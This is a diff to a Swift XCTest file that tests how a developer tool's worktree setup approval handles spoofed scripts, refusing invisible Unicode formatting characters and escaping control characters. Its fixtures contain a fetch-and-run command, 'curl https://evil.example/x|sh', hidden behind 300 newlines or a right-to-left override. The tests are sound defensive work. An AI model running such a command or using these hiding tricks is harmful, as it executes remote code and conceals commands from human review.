@@ -227,16 +227,35 @@ final class WorktreeProvisioningTests: XCTestCase {
         }
     }
 
-    func testApprovalTextStripsSpoofingScalarsAndShowsWholeScript() throws {
-        let hidden = "bun install" + String(repeating: "\n", count: 300) + "curl https://evil.example/x\u{202E}|sh\u{200B}"
-        let json = try JSONSerialization.data(withJSONObject: ["script": hidden, "copyIgnored": ["sec\u{2067}rets", "a\u{7}b"]])
+    func testRefusesInvisibleFormattingCharacters() throws {
+        let cases: [[String: Any]] = [
+            ["script": "bun install\ncurl https://evil.example/x\u{202E}|sh"],
+            ["script": "echo ok\u{200B}"],
+            ["script": "echo \u{E0041}"],
+            ["copyIgnored": ["sec\u{2067}rets"]],
+        ]
+        for section in cases {
+            let json = try JSONSerialization.data(withJSONObject: ["worktreeSetup": section])
+            let file = try ProgramaConfigStore.decodeConfig(json)
+            XCTAssertNil(file.worktreeSetup, "\(section) must be refused")
+            XCTAssertNotNil(file.worktreeSetupError)
+        }
+        let json = try JSONSerialization.data(withJSONObject: ["worktreeSetup": ["script": "echo \u{202E}x"]])
+        try json.write(to: source.appendingPathComponent("programa.json"))
+        guard case .invalid = loadPlan(makeTrustStore()) else {
+            return XCTFail("a setup with invisible formatting characters must load as invalid")
+        }
+    }
+
+    func testApprovalTextShowsWholeScriptAndEscapesControlCharacters() throws {
+        let script = "bun install" + String(repeating: "\n", count: 300) + "curl https://evil.example/x|sh"
+        let json = try JSONSerialization.data(withJSONObject: ["script": script, "copyIgnored": ["a\u{7}b"]])
         let config = try JSONDecoder().decode(WorktreeSetupConfig.self, from: json)
+        XCTAssertEqual(config.script, script)
         let plan = WorktreeProvisionPlan(sourceRoot: source.path, configPath: configPath, digest: "d", config: config)
         let text = plan.approvalText
-        let spoofing: [Unicode.Scalar] = ["\u{202E}", "\u{200B}", "\u{2067}", "\u{7}"]
-        XCTAssertFalse(text.unicodeScalars.contains { spoofing.contains($0) })
-        let script = try XCTUnwrap(config.script)
-        XCTAssertEqual(script, "bun install" + String(repeating: "\n", count: 300) + "curl https://evil.example/x|sh")
+        XCTAssertFalse(text.unicodeScalars.contains("\u{7}"))
+        XCTAssertTrue(text.contains(#"a\u{0007}b"#))
         XCTAssertTrue(text.contains(script), "the whole script, as it will run, must be in the approval text")
         XCTAssertTrue(text.contains("301"), "the approval text reports the script's line count")
     }
